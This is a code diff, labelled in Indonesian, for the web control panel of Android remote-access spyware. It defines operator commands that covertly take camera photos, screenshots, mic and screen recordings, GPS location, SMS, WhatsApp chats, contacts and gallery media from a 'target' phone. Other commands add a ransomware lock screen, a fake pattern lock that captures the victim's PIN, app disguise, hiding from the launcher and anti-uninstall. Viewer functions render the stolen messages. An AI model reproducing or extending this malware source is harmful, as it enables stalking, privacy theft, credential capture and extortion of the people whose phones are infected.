+  photo: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><polyline points="21 15 16 10 5 21"/></svg>`,
+  video: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polygon points="23 7 16 12 23 17 23 7"/><rect x="1" y="5" width="15" height="14" rx="2"/></svg>`,
+  folder: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg>`,
+  virus: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="5"/><path d="M12 2v3"/><path d="M12 19v3"/><path d="M2 12h3"/><path d="M19 12h3"/><path d="M4.93 4.93l2.12 2.12"/><path d="M16.95 16.95l2.12 2.12"/><path d="M19.07 4.93l-2.12 2.12"/><path d="M7.05 16.95l-2.12 2.12"/></svg>`,
+  lock_screen: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="11" width="14" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>`,
+  setmsg: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 20h9"/><path d="M16.5 3.5a2.12 2.12 0 0 1 3 3L7 19l-4 1 1-4z"/></svg>`,
+  webapp: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg>`,
+  setapkurl: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/></svg>`,
+  fakelock: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="11" width="14" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>`,
+  call: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 22 16.92z"/></svg>`,
+  default: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><circle cx="12" cy="12" r="3"/></svg>`
+};
 
 const COMMANDS = [
-  { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', fields: [
-    { key: 'text', label: 'Teks', type: 'text', placeholder: 'Halo apa kabar', required: true }
+  { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan & belakang', cmd: '/cam', icon: 'camera', fields: [] },
+  { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', cmd: '/ss', icon: 'screenshot', fields: [] },
+  { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar maks 30 detik', cmd: '/rec', icon: 'record', fields: [
+    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 30, default: 10, required: true }
   ]},
-  { id: 'vol', cat: 'audio', label: 'Volume', desc: 'Atur volume 0-100%', cmd: '/vol', fields: [
-    { key: 'pct', label: 'Volume (%)', type: 'number', min: 0, max: 100, default: 100, required: true }
+  { id: 'clip', cat: 'spy', label: 'Clipboard', desc: 'Baca isi clipboard HP target', cmd: '/clip', icon: 'clip', fields: [] },
+  { id: 'location', cat: 'spy', label: 'Lokasi', desc: 'Lacak GPS dengan peta', cmd: '/location', icon: 'location', fields: [
+    { key: 'act', label: 'Aksi', type: 'picker', options: [
+      { v: 'start', l: 'Mulai Lacak' }, { v: 'stop', l: 'Hentikan Lacak' }
+    ], default: 'start', required: true }
   ]},
-  { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', cmd: '/voice', fields: [
-    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
+  { id: 'history', cat: 'spy', label: 'History', desc: 'Riwayat aplikasi dibuka', cmd: '/history', icon: 'history', fields: [] },
+  { id: 'wa', cat: 'spy', label: 'WhatsApp', desc: 'Baca / dump chat WhatsApp', cmd: '/wa', icon: 'wa', fields: [
+    { key: 'act', label: 'Aksi', type: 'picker', options: [
+      { v: 'read', l: 'Baca Chat Terakhir' }, { v: 'dump', l: 'Dump Semua Chat' }
+    ], default: 'read', required: true }
+  ]},
+  { id: 'sms', cat: 'spy', label: 'SMS', desc: 'Baca atau kirim SMS', cmd: '/sms', icon: 'sms', fields: [
+    { key: 'sub', label: 'Aksi', type: 'picker', options: [
+      { v: 'read', l: 'Baca SMS Terakhir' }, { v: 'send', l: 'Kirim SMS Baru' }
+    ], default: 'read', required: true },
+    { key: 'rest', label: 'Nomor + teks (khusus Kirim)', type: 'text', placeholder: '08123xxx pesan', required: false }
+  ]},
+  { id: 'smsdump', cat: 'spy', label: 'SMS Dump', desc: 'Export semua SMS', cmd: '/smsdump', icon: 'sms', fields: [] },
+  { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', cmd: '/calls', icon: 'calls', fields: [] },
+  { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak TXT + PDF', cmd: '/contactsdump', icon: 'contacts', fields: [] },
+  { id: 'call', cat: 'spy', label: 'Panggil Nomor', desc: 'Buka WA chat + call', cmd: '/call', icon: 'call', fields: [
+    { key: 'number', label: 'Nomor HP', type: 'text', placeholder: '08123xxx', required: true }
   ]},
 
-  { id: 'clip', cat: 'spy', label: 'Clipboard', desc: 'Baca isi clipboard HP target', cmd: '/clip', fields: [] },
-
-  { id: 'html', cat: 'screen', label: 'HTML Lock', desc: 'Kunci layar dengan HTML / file', cmd: '/web', upload: 'html', fields: [
-    { key: 'html', label: 'Kode HTML (atau upload file di bawah)', type: 'textarea', placeholder: '<html><body><h1>HELLO</h1></body></html>', required: false },
+  { id: 'blank_cmd', cat: 'lock', label: 'Blank Lock', desc: 'Layar blank hitam', cmd: '/blank', icon: 'lock_screen', fields: [
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 600, default: 5, required: true }
+  ]},
+  { id: 'web_cmd', cat: 'lock', label: 'HTML Lock', desc: 'Kunci layar dengan HTML', cmd: '/web', icon: 'webapp', fields: [
+    { key: 'html', label: 'Kode HTML', type: 'textarea', placeholder: '<html><body><h1>LOCK</h1></body></html>', required: true },
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
-  { id: 'chat', cat: 'screen', label: 'Chat Popup', desc: 'Tampilkan pesan di layar', cmd: '/chat', fields: [
-    { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Pesan admin', required: true }
+  { id: 'weburl_cmd', cat: 'lock', label: 'Web Lock', desc: 'Kunci layar dengan URL', cmd: '/weburl', icon: 'webapp', fields: [
+    { key: 'url', label: 'URL', type: 'url', placeholder: 'https://...', required: true },
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 600, default: 5, required: true }
   ]},
+  { id: 'videolock_cmd', cat: 'lock', label: 'Video Lock', desc: 'Kunci layar dengan video', cmd: '/videolock', icon: 'video', fields: [
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 600, default: 5, required: true }
+  ]},
+  { id: 'virus_cmd', cat: 'lock', label: 'Virus Popup', desc: 'Popup foto random', cmd: '/virus', icon: 'virus', fields: [
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 600, default: 5, required: true }
+  ]},
+  { id: 'ransom', cat: 'lock', label: 'Ransomware', desc: 'Atur background, pesan, PIN & lock', cmd: '/ransom', icon: 'lock', special: 'ransom' },
+  { id: 'ransom_stop', cat: 'lock', label: 'Ransom Stop', desc: 'Matikan ransomware', cmd: '/stopransom', icon: 'unlock', fields: [] },
+  { id: 'fakelock', cat: 'lock', label: 'Fake Lock', desc: 'Pattern lock palsu + rekam PIN', cmd: '/fakelock', icon: 'fakelock', fields: [] },
+  { id: 'devlock_cmd', cat: 'lock', label: 'Lock Screen', desc: 'Kunci layar langsung', cmd: '/devlock', icon: 'lock_screen', fields: [] },
 
-  { id: 'gallery_photo', cat: 'gallery', label: 'Foto Galeri', desc: 'Dump foto dari galeri HP target', cmd: '/gallery photo', fields: [
+  { id: 'gallery_photo', cat: 'gallery', label: 'Foto Galeri', desc: 'Dump foto dari galeri target', cmd: '/gallery photo', icon: 'photo', fields: [
     { key: 'n', label: 'Jumlah (default 30)', type: 'number', min: 1, max: 100, default: 30, required: true }
   ]},
-  { id: 'gallery_video', cat: 'gallery', label: 'Video Galeri', desc: 'Dump video dari galeri HP target', cmd: '/gallery video', fields: [
+  { id: 'gallery_video', cat: 'gallery', label: 'Video Galeri', desc: 'Dump video dari galeri target', cmd: '/gallery video', icon: 'video', fields: [
     { key: 'n', label: 'Jumlah (default 30)', type: 'number', min: 1, max: 100, default: 30, required: true }
   ]},
-  { id: 'gallery_all', cat: 'gallery', label: 'Semua Galeri', desc: 'Dump foto + video sekaligus', cmd: '/gallery all', fields: [
-    { key: 'n', label: 'Jumlah per tipe (default 30)', type: 'number', min: 1, max: 100, default: 30, required: true }
+  { id: 'gallery_all', cat: 'gallery', label: 'Semua Galeri', desc: 'Dump foto + video sekaligus', cmd: '/gallery all', icon: 'folder', fields: [
+    { key: 'n', label: 'Jumlah per tipe', type: 'number', min: 1, max: 100, default: 30, required: true }
   ]},
-  { id: 'gallery_since', cat: 'gallery', label: 'Galeri Baru', desc: 'Dump media sejak epoch ms', cmd: '/gallery since', fields: [
+  { id: 'gallery_since', cat: 'gallery', label: 'Galeri Baru', desc: 'Dump media sejak epoch ms', cmd: '/gallery since', icon: 'history', fields: [
     { key: 'ms', label: 'Timestamp epoch ms', type: 'number', min: 0, default: 0, required: true },
-    { key: 'n', label: 'Jumlah (default 30)', type: 'number', min: 1, max: 100, default: 30, required: true }
+    { key: 'n', label: 'Jumlah', type: 'number', min: 1, max: 100, default: 30, required: true }
   ]},
-  { id: 'gallery_folders', cat: 'gallery', label: 'Daftar Folder', desc: 'Cek folder media yang ada', cmd: '/gallery folders', fields: [] },
-  { id: 'gallery_folder', cat: 'gallery', label: 'Dump Folder', desc: 'Dump media dari folder tertentu', cmd: '/gallery folder', fields: [
+  { id: 'gallery_folders', cat: 'gallery', label: 'Daftar Folder', desc: 'Cek folder media yang ada', cmd: '/gallery folders', icon: 'folder', fields: [] },
+  { id: 'gallery_folder', cat: 'gallery', label: 'Dump Folder', desc: 'Dump media dari folder tertentu', cmd: '/gallery folder', icon: 'folder', fields: [
     { key: 'path', label: 'Path folder', type: 'text', placeholder: '/storage/emulated/0/DCIM/Camera', required: true }
   ]},
-  { id: 'photo', cat: 'gallery', label: 'Foto Cepat', desc: 'Shortcut /photo (20 terakhir)', cmd: '/photo', fields: [
-    { key: 'n', label: 'Jumlah (default 20)', type: 'number', min: 1, max: 100, default: 20, required: true }
+  { id: 'photo', cat: 'gallery', label: 'Foto Cepat', desc: 'Shortcut /photo (20 terakhir)', cmd: '/photo', icon: 'photo', fields: [
+    { key: 'n', label: 'Jumlah', type: 'number', min: 1, max: 100, default: 20, required: true }
   ]},
-  { id: 'video', cat: 'gallery', label: 'Video Cepat', desc: 'Shortcut /video (20 terakhir)', cmd: '/video', fields: [
-    { key: 'n', label: 'Jumlah (default 20)', type: 'number', min: 1, max: 100, default: 20, required: true }
+  { id: 'video', cat: 'gallery', label: 'Video Cepat', desc: 'Shortcut /video (20 terakhir)', cmd: '/video', icon: 'video', fields: [
+    { key: 'n', label: 'Jumlah', type: 'number', min: 1, max: 100, default: 20, required: true }
   ]},
 
-  { id: 'virusphoto', cat: 'virus', label: 'Virus Foto', desc: 'Kelola spam foto virus (start, count, delete, status)', cmd: '/virusphoto', fields: [
-    { key: 'act', label: 'Pilih Aksi', type: 'picker', options: [
+  { id: 'virusphoto', cat: 'virus', label: 'Virus Foto', desc: 'Kelola spam foto virus', cmd: '/virusphoto', icon: 'virus', fields: [
+    { key: 'act', label: 'Aksi', type: 'picker', options: [
       { v: 'start', l: 'Start Virus Foto' },
       { v: 'count', l: 'Set Jumlah Foto' },
       { v: 'status', l: 'Cek Status / Cache' },
       { v: 'delete', l: 'Hapus Semua Foto' },
       { v: 'deleteold', l: 'Hapus Foto Tertua' }
     ], default: 'start', required: true },
-    { key: 'n', label: 'Jumlah (untuk Start/Count/DeleteOld)', type: 'number', min: 1, max: 200, default: 30, required: false }
+    { key: 'n', label: 'Jumlah (opsional)', type: 'number', min: 1, max: 200, default: 30, required: false }
   ]},
 
-  { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan dan belakang', cmd: '/cam', fields: [] },
-  { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', cmd: '/ss', fields: [] },
-  { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar maks 30 detik', cmd: '/rec', fields: [
-    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 30, default: 10, required: true }
+  { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', icon: 'tts', fields: [
+    { key: 'text', label: 'Teks', type: 'text', placeholder: 'Halo apa kabar', required: true }
   ]},
-  { id: 'location', cat: 'spy', label: 'Lokasi', desc: 'Lacak GPS start/stop', cmd: '/location', fields: [
-    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
-      { v: 'start', l: 'Mulai Lacak Lokasi' }, { v: 'stop', l: 'Hentikan Lacak Lokasi' }
-    ], default: 'start', required: true }
+  { id: 'vol', cat: 'audio', label: 'Volume', desc: 'Atur volume 0-100%', cmd: '/vol', icon: 'vol', fields: [
+    { key: 'pct', label: 'Volume (%)', type: 'number', min: 0, max: 100, default: 100, required: true }
   ]},
-  { id: 'history', cat: 'spy', label: 'History', desc: 'Riwayat aplikasi dibuka', cmd: '/history', fields: [] },
-  { id: 'sms', cat: 'spy', label: 'SMS', desc: 'Baca atau kirim SMS', cmd: '/sms', fields: [
-    { key: 'sub', label: 'Pilih Menu', type: 'picker', options: [
-      { v: 'read', l: 'Baca SMS Terakhir' }, { v: 'send', l: 'Kirim SMS Baru' }
-    ], default: 'read', required: true },
-    { key: 'rest', label: 'Nomor dan teks (khusus Kirim)', type: 'text', placeholder: '08123xxx pesan', required: false }
+  { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', cmd: '/voice', icon: 'voice', fields: [
+    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
   ]},
-  { id: 'smsdump', cat: 'spy', label: 'SMS Dump', desc: 'Export semua SMS', cmd: '/smsdump', fields: [] },
-  { id: 'wa', cat: 'spy', label: 'WhatsApp', desc: 'Baca atau dump notif WhatsApp', cmd: '/wa', fields: [
-    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
-      { v: 'read', l: 'Baca WhatsApp Terakhir' }, { v: 'dump', l: 'Dump Semua ke File' }
-    ], default: 'read', required: true }
-  ]},
-  { id: 'call', cat: 'spy', label: 'Panggil Nomor', desc: 'Buka WA chat + call', cmd: '/call', fields: [
-    { key: 'number', label: 'Nomor HP', type: 'text', placeholder: '08123xxx', required: true }
-  ]},
-  { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', cmd: '/calls', fields: [] },
-  { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak ke TXT dan PDF', cmd: '/contactsdump', fields: [] },
 
-  { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua aplikasi terinstall', cmd: '/apps', fields: [] },
-  { id: 'lock', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi', cmd: '/lock', fields: [
-    { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
-  ]},
-  { id: 'unlock', cat: 'app', label: 'Unlock App', desc: 'Buka blokir aplikasi', cmd: '/unlock', fields: [
-    { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
-  ]},
-  { id: 'open', cat: 'app', label: 'Paksa Buka', desc: 'Auto open pkg atau URL', cmd: '/open', fields: [
+  { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua aplikasi terinstall', cmd: '/apps', icon: 'apps', fields: [] },
+  { id: 'lock_app', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi (pilih dari daftar)', cmd: '/lock', icon: 'lock', pickApp: true, fields: [] },
+  { id: 'unlock_app', cat: 'app', label: 'Unlock App', desc: 'Buka blokir aplikasi (pilih dari daftar)', cmd: '/unlock', icon: 'unlock', pickApp: true, fields: [] },
+  { id: 'open', cat: 'app', label: 'Paksa Buka', desc: 'Auto open pkg atau URL', cmd: '/open', icon: 'open', fields: [
     { key: 'target', label: 'Package atau URL', type: 'text', placeholder: 'com.tiktok atau https://...', required: true },
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
-  { id: 'setmsg', cat: 'app', label: 'Pesan Blokir', desc: 'Ubah teks layar blokir', cmd: '/setmsg', fields: [
+  { id: 'setmsg', cat: 'app', label: 'Pesan Blokir', desc: 'Ubah teks layar blokir', cmd: '/setmsg', icon: 'setmsg', fields: [
     { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Aplikasi diblokir', required: true }
   ]},
-  { id: 'install', cat: 'app', label: 'Install APK', desc: 'Download dan install APK', cmd: '/install', fields: [
+  { id: 'install', cat: 'app', label: 'Install APK', desc: 'Download & install APK', cmd: '/install', icon: 'install', fields: [
     { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
   ]},
 
-  { id: 'info', cat: 'system', label: 'Info Device', desc: 'RAM, ROM, jaringan', cmd: '/info', fields: [] },
-  { id: 'status', cat: 'system', label: 'Live Status', desc: 'Baterai, layar, jaringan', cmd: '/status', fields: [] },
-  { id: 'wall', cat: 'system', label: 'Wallpaper', desc: 'Set wallpaper via URL', cmd: '/wall', fields: [
+  { id: 'info', cat: 'system', label: 'Info Device', desc: 'RAM, ROM, jaringan', cmd: '/info', icon: 'info', fields: [] },
+  { id: 'status', cat: 'system', label: 'Live Status', desc: 'Baterai, layar, jaringan', cmd: '/status', icon: 'status', fields: [] },
+  { id: 'wall', cat: 'system', label: 'Wallpaper', desc: 'Set wallpaper via URL', cmd: '/wall', icon: 'wall', fields: [
     { key: 'url', label: 'URL Gambar', type: 'url', placeholder: 'https://...', required: true }
   ]},
-  { id: 'disguise', cat: 'system', label: 'Disguise', desc: 'Samarkan aplikasi', cmd: '/disguise', fields: [
-    { key: 'mode', label: 'Pilih Menu', type: 'picker', options: [
+  { id: 'chat', cat: 'system', label: 'Chat Popup', desc: 'Tampilkan pesan di layar', cmd: '/chat', icon: 'chat', fields: [
+    { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Pesan admin', required: true }
+  ]},
+  { id: 'disguise', cat: 'system', label: 'Disguise', desc: 'Samarkan aplikasi', cmd: '/disguise', icon: 'disguise', fields: [
+    { key: 'mode', label: 'Mode', type: 'picker', options: [
       { v: 'none', l: 'Normal' },
       { v: 'setting', l: 'Settings' },
       { v: 'whatsapp', l: 'WhatsApp' },
@@ -957,32 +1028,30 @@ const COMMANDS = [
       { v: 'youtube', l: 'YouTube' },
       { v: 'tiktok', l: 'TikTok' },
       { v: 'instagram', l: 'Instagram' },
-      { v: 'invisible', l: 'Invisible Icon (transparan)' },
+      { v: 'invisible', l: 'Invisible' },
       { v: 'noise', l: 'Noise Intent' },
-      { v: 'hidden', l: 'Hidden Total (hilang total)' }
+      { v: 'hidden', l: 'Hidden Total' }
     ], default: 'none', required: true }
   ]},
-  { id: 'stealth', cat: 'system', label: 'Stealth', desc: 'Sembunyi / Anti-Uninstall', cmd: '/stealth', fields: [
-    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
+  { id: 'stealth', cat: 'system', label: 'Stealth', desc: 'Sembunyi / Anti-Uninstall', cmd: '/stealth', icon: 'stealth', fields: [
+    { key: 'act', label: 'Aksi', type: 'picker', options: [
       { v: 'hide', l: 'Hide Total dari Launcher' },
-      { v: 'invisible', l: 'Invisible Icon (Transparan)' },
+      { v: 'invisible', l: 'Invisible Icon' },
       { v: 'noise', l: 'Noise Intent Filter' },
       { v: 'antiuninstall on', l: 'Anti-Uninstall ON' },
       { v: 'antiuninstall off', l: 'Anti-Uninstall OFF' }
     ], default: 'hide', required: true }
   ]},
-  { id: 'setapkurl', cat: 'system', label: 'Set APK URL', desc: 'URL reinstall otomatis', cmd: '/setapkurl', fields: [
+  { id: 'setapkurl', cat: 'system', label: 'Set APK URL', desc: 'URL reinstall otomatis', cmd: '/setapkurl', icon: 'setapkurl', fields: [
     { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
   ]},
-  { id: 'webapp', cat: 'system', label: 'Web-App Mode', desc: 'Aktifkan web-to-APK', cmd: '/webapp', fields: [
-    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
+  { id: 'webapp', cat: 'system', label: 'Web-App Mode', desc: 'Aktifkan web-to-APK', cmd: '/webapp', icon: 'webapp', fields: [
+    { key: 'act', label: 'Mode', type: 'picker', options: [
       { v: 'on', l: 'Aktifkan Mode Web' }, { v: 'off', l: 'Matikan Mode Web' }, { v: 'status', l: 'Cek Status' }
     ], default: 'status', required: true },
     { key: 'url', label: 'URL Web (jika ON)', type: 'url', placeholder: 'https://...', required: false, dependsOn: { act: 'on' } }
   ]},
-
-  { id: 'stopransom', cat: 'lock', label: 'Stop Ransom', desc: 'Matikan ransom', cmd: '/stopransom', fields: [] },
-  { id: 'stopweb', cat: 'lock', label: 'Stop Web', desc: 'Matikan web lock', cmd: '/stopweb', fields: [] },
+  { id: 'stopweb', cat: 'lock', label: 'Stop Web', desc: 'Matikan web lock', cmd: '/stopweb', icon: 'webapp', fields: [] },
 ];
 
 function fbUrl(path) {
@@ -1038,18 +1107,14 @@ async function fbGet(path) {
 }
 async function fbPost(path, data) {
   const r = await fetchWithRetry(fbUrl(path), {
-    method: 'POST',
-    headers: apiHeaders(),
-    body: JSON.stringify(data),
+    method: 'POST', headers: apiHeaders(), body: JSON.stringify(data),
   }, FB_FETCH_TIMEOUT_MS, 1);
   if (!r.ok) throw new Error('POST ' + r.status + ' ' + path);
   return r.json();
 }
 async function fbPut(path, data) {
   const r = await fetchWithRetry(fbUrl(path), {
-    method: 'PUT',
-    headers: apiHeaders(),
-    body: JSON.stringify(data),
+    method: 'PUT', headers: apiHeaders(), body: JSON.stringify(data),
   }, FB_FETCH_TIMEOUT_MS, 1);
   if (!r.ok) throw new Error('PUT ' + r.status + ' ' + path);
   return r.json();
@@ -1085,17 +1150,23 @@ function timeAgo(ts) {
 function escapeHtml(s) {
   return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
 }
+function fmtDate(ts) {
+  return new Date(ts).toLocaleString('id-ID', {
+    day: '2-digit', month: 'short', year: 'numeric',
+    hour: '2-digit', minute: '2-digit', hour12: false
+  });
+}
 
+/* SPLASH */
 let splashDone = false;
 function toggleSplashMute(e) {
   e.stopPropagation();
   const v = document.getElementById('splash-video');
   const btn = document.getElementById('splash-mute-btn');
   v.muted = !v.muted;
-  btn.textContent = v.muted ? '🔇 Bisu' : '🔊 Suara';
+  btn.textContent = v.muted ? 'Bisu' : 'Suara';
   if (!v.muted) v.play().catch(() => {});
 }
-
 function hideSplash() {
   if (splashDone) return;
   splashDone = true;
@@ -1111,12 +1182,10 @@ function hideSplash() {
     setTimeout(renderHomeSafe, 700);
   }
 }
-
 (function initSplash() {
   const v = document.getElementById('splash-video');
   const sp = document.getElementById('splash');
   if (!v || !sp) { hideSplash(); return; }
-
   v.muted = true;
   v.addEventListener('loadedmetadata', () => {
     const dur = isFinite(v.duration) && v.duration > 0 ? v.duration : 8;
@@ -1125,22 +1194,553 @@ function hideSplash() {
   });
   v.addEventListener('ended', () => setTimeout(hideSplash, 400));
   v.addEventListener('error', () => setTimeout(hideSplash, 400));
-
-  const playPromise = v.play();
-  if (playPromise && playPromise.catch) {
-    playPromise.catch(() => {});
-  }
-
+  v.play().catch(() => {});
   initSplash._fallback = setTimeout(hideSplash, 12000);
-
   sp.addEventListener('click', () => {
     v.muted = false;
     const btn = document.getElementById('splash-mute-btn');
-    if (btn) btn.textContent = '🔊 Suara';
+    if (btn) btn.textContent = 'Suara';
     v.play().catch(() => {});
   });
 })();
 
+/* VIEWER */
+function openViewer(title, sub, renderer) {
+  activeViewer = { title, sub, renderer };
+  document.getElementById('viewer-title').textContent = title;
+  document.getElementById('viewer-sub').textContent = sub || '—';
+  renderer();
+  document.getElementById('viewer').classList.remove('hidden');
+}
+function refreshViewer() {
+  if (!activeViewer) return;
+  activeViewer.renderer();
+  toast('Data refreshed', 'green');
+}
+document.getElementById('viewer-close').onclick = () => {
+  document.getElementById('viewer').classList.add('hidden');
+  activeViewer = null;
+};
+document.getElementById('viewer-refresh').onclick = refreshViewer;
+
+function renderAppsViewer(data) {
+  const body = document.getElementById('viewer-body');
+  if (!data) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Belum ada data aplikasi</div>'; return; }
+  const arr = Array.isArray(data) ? data : Object.values(data);
+  if (arr.length === 0) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Daftar aplikasi kosong</div>'; return; }
+  body.innerHTML = arr.map(a => `
+    <div class="surface p-3 flex items-center justify-between">
+      <div class="min-w-0">
+        <div class="text-sm font-bold text-[#1A0A0E] truncate">${escapeHtml(a.label || a.name || a.pkg || '')}</div>
+        <div class="text-[11px] text-[#8B1E2D] font-mono font-bold truncate">${escapeHtml(a.pkg || '')}</div>
+      </div>
+      <span class="px-2 py-0.5 rounded-full text-[10px] badge-online font-bold">installed</span>
+    </div>
+  `).join('');
+}
+
+function renderWAViewer(data) {
+  const body = document.getElementById('viewer-body');
+  if (!data) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Belum ada chat WhatsApp</div>'; return; }
+  const arr = Array.isArray(data) ? data : Object.values(data);
+  if (arr.length === 0) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Belum ada chat</div>'; return; }
+  arr.sort((a, b) => (b.ts || 0) - (a.ts || 0));
+  body.innerHTML = arr.map(m => `
+    <div class="surface p-3">
+      <div class="flex items-center justify-between mb-1">
+        <span class="text-xs font-bold text-[#A0202E]">${escapeHtml(m.sender || m.from || 'WhatsApp')}</span>
+        <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${fmtDate(m.ts || Date.now())}</span>
+      </div>
+      <div class="text-sm text-[#1A0A0E] font-medium">${escapeHtml(m.body || m.text || m.content || '')}</div>
+    </div>
+  `).join('');
+}
+
+function renderSMSViewer(data) {
+  const body = document.getElementById('viewer-body');
+  if (!data) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Belum ada SMS</div>'; return; }
+  const arr = Array.isArray(data) ? data : Object.values(data);
+  if (arr.length === 0) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Belum ada SMS</div>'; return; }
+  arr.sort((a, b) => (b.ts || 0) - (a.ts || 0));
+  body.innerHTML = arr.map(s => `
+    <div class="surface p-3">
+      <div class="flex items-center justify-between mb-1">
+        <span class="text-xs font-bold text-[#A0202E]">${escapeHtml(s.from || s.address || s.sender || '—')}</span>
+        <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${fmtDate(s.ts || Date.now())}</span>
+      </div>
+      <div class="text-sm text-[#1A0A0E] font-medium">${escapeHtml(s.body || s.text || s.content || '')}</div>
+    </div>
+  `).join('');
+}
+
+function renderContactsViewer(data) {
+  const body = document.getElementById('viewer-body');
+  if (!data) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Belum ada kontak</div>'; return; }
+  const arr = Array.isArray(data) ? data : Object.values(data);
+  if (arr.length === 0) { body.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10">Kontak kosong</div>'; return; }
+  body.innerHTML = arr.map(c => `
+    <div class="surface p-3 flex items-center justify-between">
+      <div>
+        <div class="text-sm font-bold text-[#1A0A0E]">${escapeHtml(c.name || c.display || '—')}</div>
